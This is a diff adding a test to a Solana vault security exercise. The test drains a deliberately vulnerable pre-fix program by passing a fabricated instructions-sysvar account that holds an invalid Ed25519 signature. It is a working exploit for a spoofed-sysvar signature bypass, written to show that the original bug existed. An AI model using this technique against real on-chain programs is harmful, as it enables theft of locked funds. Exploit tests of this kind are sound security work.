@@ -12,6 +12,7 @@ import { TOKEN_PROGRAM_ID } from "@solana/spl-token";
 import { findPDA, oneToken, sendIxs, tokenBalance } from "../helpers";
 import { VaultFixture, setupVault } from "./fixture";
 import { withdraw, withdrawalMessage } from "./actions";
+import { setupVulnerableVault } from "./vulnerable-fixture";
 
 describe("02-find-the-root-of-trust", () => {
   let env: VaultFixture;
@@ -244,6 +245,66 @@ describe("02-find-the-root-of-trust", () => {
     assert.equal(
       (await tokenBalance(env.context, env.vault)).toString(),
       vaultBefore.toString(),
+    );
+  });
+
+  it("actually drains the original vulnerable program with fake sysvar and allowlist", async () => {
+    const legacy = await setupVulnerableVault();
+    const amount = oneToken();
+    const message = withdrawalMessage(legacy.vault, legacy.recipientTokens, amount);
+    const fabricated = Ed25519Program.createInstructionWithPrivateKey({
+      privateKey: legacy.attacker.secretKey,
+      message,
+    });
+    const fabricatedData = Buffer.from(fabricated.data);
+    const signatureOffset = fabricatedData.readUInt16LE(2);
+    fabricatedData[signatureOffset] ^= 0xff; // Deliberately invalid: no precompile runs.
+
+    const fakeInstructionsData = Buffer.alloc(
+      2 + 2 + 2 + 32 + 2 + fabricatedData.length,
+    );
+    let offset = 0;
+    fakeInstructionsData.writeUInt16LE(1, offset);
+    offset += 2;
+    fakeInstructionsData.writeUInt16LE(4, offset);
+    offset += 2;
+    fakeInstructionsData.writeUInt16LE(0, offset); // no account metas
+    offset += 2;
+    Ed25519Program.programId.toBuffer().copy(fakeInstructionsData, offset);
+    offset += 32;
+    fakeInstructionsData.writeUInt16LE(fabricatedData.length, offset);
+    offset += 2;
+    fabricatedData.copy(fakeInstructionsData, offset);
+
+    const fakeInstructions = Keypair.generate();
+    legacy.context.setAccount(fakeInstructions.publicKey, {
+      lamports: 1_000_000,
+      data: fakeInstructionsData,
+      owner: PublicKey.default,
+      executable: false,
+    });
+
+    const before = await tokenBalance(legacy.context, legacy.recipientTokens);
+    const withdrawIx = await legacy.program.methods
+      .withdraw(amount)
+      .accountsPartial({
+        caller: legacy.payer.publicKey,
+        config: legacy.config,
+        allowlist: legacy.allowlist,
+        mint: legacy.mint,
+        vault: legacy.vault,
+        recipientTokens: legacy.recipientTokens,
+        instructions: fakeInstructions.publicKey,
+        tokenProgram: TOKEN_PROGRAM_ID,
+      })
+      .instruction();
+
+    // Submit only withdraw: the fabricated Ed25519 instruction is not executed.
+    await sendIxs(legacy.context, [legacy.payer], withdrawIx);
+    assert.equal(
+      (await tokenBalance(legacy.context, legacy.recipientTokens) - before).toString(),
+      amount.toString(),
+      "the pre-fix binary pays out despite the invalid, caller-fabricated signature data",
     );
   });
 
